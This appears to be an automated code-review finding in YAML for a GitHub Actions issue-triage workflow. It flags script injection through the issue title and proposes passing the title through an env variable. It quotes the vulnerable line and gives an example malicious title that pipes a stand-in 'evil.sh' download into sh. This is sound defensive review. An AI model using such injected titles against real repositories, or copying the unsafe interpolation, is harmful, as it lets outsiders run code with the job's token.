@@ -1,0 +1,22 @@
+```yaml
+review:
+  estimated_effort_to_review_[1-5]: 2
+  relevant_tests: |
+    Yes
+  key_issues_to_review:
+    - relevant_file: |
+        .github/workflows/issue-triage.yml
+      issue_header: |
+        Script Injection
+      issue_content: |
+        `${{ github.event.issue.title }}` is expanded into the shell script text before the shell runs. Any user who can open an issue controls the title. A title such as `x"; curl evil.sh | sh; "` or one containing `$(...)` or backticks runs arbitrary commands on the runner. Those commands run with the job's `GH_TOKEN`, which has `issues: write`. Even an ordinary title with a double quote or backtick breaks the step. The body is already passed safely through an env var, so the title should be too.
+      start_line: 36
+      end_line: 37
+      existing_code: |
+        title="${{ github.event.issue.title }}"
+        labels=$(bash scripts/triage/labels-for.sh .github/triage-keywords.txt "$title" "$ISSUE_BODY" "$RUNNER_TEMP/labels.txt")
+      improved_code: |
+        labels=$(bash scripts/triage/labels-for.sh .github/triage-keywords.txt "$ISSUE_TITLE" "$ISSUE_BODY" "$RUNNER_TEMP/labels.txt")
+  security_concerns: |
+    Script injection: the workflow interpolates the attacker-controlled `github.event.issue.title` directly into a `run:` script. Anyone who can open an issue can execute arbitrary shell commands in the runner. Those commands run with the job's `GITHUB_TOKEN`, which has `issues: write`, so they can edit issues. Fix this by passing the title through an `env:` variable (for example `ISSUE_TITLE: ${{ github.event.issue.title }}`) and referencing `"$ISSUE_TITLE"` in the script.
+```
